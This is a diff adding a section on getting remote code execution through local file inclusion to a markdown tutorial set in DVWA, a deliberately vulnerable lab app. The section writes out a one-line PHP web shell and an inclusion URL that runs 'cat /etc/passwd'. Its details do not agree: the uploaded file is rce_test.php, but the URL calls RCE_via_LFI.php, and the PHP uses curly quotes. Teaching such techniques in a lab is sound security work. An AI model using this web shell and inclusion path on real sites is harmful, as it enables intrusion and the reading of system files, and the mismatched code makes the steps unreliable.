@@ -184,6 +184,36 @@ http://host/dvwa/vulnerabilities/fi/?page=../../../../var/log/www-data
 When we try it, the page page is redirected to php info page, indicating the RCE via LFI worked.
 
 
+**Uploading Files**
+
+If the application has some way to upload files, then we can upload PHP files (or bypass the filters) via LFI vulnerability as long you know the path of the uploaded file. 
+Example:
+
+
+Let's create a file called rce_test.php
+
+```
+<?php system($_GET[‘cmd’]); ?>
+````
+
+On DVWA, under the File Upload tab, upload rce_test.php. 
+DVWA shows you the path of the file we just uploaded.  However, a lot of websites do not show the user the filepath. In this case, we need to brute force through the common directories. 
+
+This is the directory where our file was uploaded.
+
+
+```
+../../hackable/uploads/rce_test.php 
+```
+
+Now, under the File Inclusion tab, and also knowing the filepath, all we do is to implement the path and also the parameter for **cmd** (in this case, **cat /etc/passwd/**)
+
+
+```
+http://host/DVWA-master/vulnerabilities/fi/?page=../../hackable/uploads/RCE_via_LFI.php?cmd=cat /etc/passwd
+```
+
+
 # Resources
 * https://www.getastra.com/blog/cms/your-guide-to-defending-against-lfi-and-rfi-attacks/
 * https://www.owasp.org/index.php/Testing_for_Local_File_Inclusion
